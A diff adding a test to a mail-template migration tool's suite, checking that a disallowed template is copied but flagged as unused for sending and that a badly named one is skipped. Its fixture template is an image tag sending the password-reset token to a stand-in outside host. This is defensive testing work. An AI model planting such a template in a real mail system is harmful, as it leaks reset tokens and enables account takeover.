@@ -211,6 +211,22 @@ describe('[MPKV] bin/migrate-platform.js: every platform row family', function (
     assert.strictEqual(await pg.getPlatformKv('oauth-client/fresh-' + suffix), '"from source"');
     assert.strictEqual(await pg.getPlatformKv('oauth-client/x-' + suffix), '"already there"');
   });
+
+  it('[MPK6] a mail template that is not allowed is copied and reported (the shipped one is sent in its place), one with a bad name is left behind', async () => {
+    const refused = '| <img src="//other.example/?t=#{RESET_TOKEN}">';
+    await rq.setMailTemplate('reset-password', 'fr', 'html', refused);
+    await rq.setMailTemplate('reset-password', 'fr', 'subject', '| Mine');
+    await rq.setMailTemplate('UPPER', 'fr', 'html', 'p x');
+    const out = quiet();
+    await migrate(rq, pg, { dryRun: false, force: false, log: out.log });
+    assert.strictEqual(await pg.getMailTemplate('reset-password', 'fr', 'html'), refused);
+    assert.strictEqual(await pg.getMailTemplate('reset-password', 'fr', 'subject'), '| Mine');
+    assert.strictEqual((await pg.getAllMailTemplates()).length, 2);
+    const text = out.lines.join('\n');
+    assert.match(text, /^copying, not used for sending: mail template reset-password\/fr\/html: /m);
+    assert.match(text, /^skipping mail template "UPPER"\/fr\/html: /m);
+    assert.match(text, /^migrating +2 {2}mail templates$/m);
+  });
 });
 
 // The rqlite side of the tool, on a private rqlited that requires HTTP API
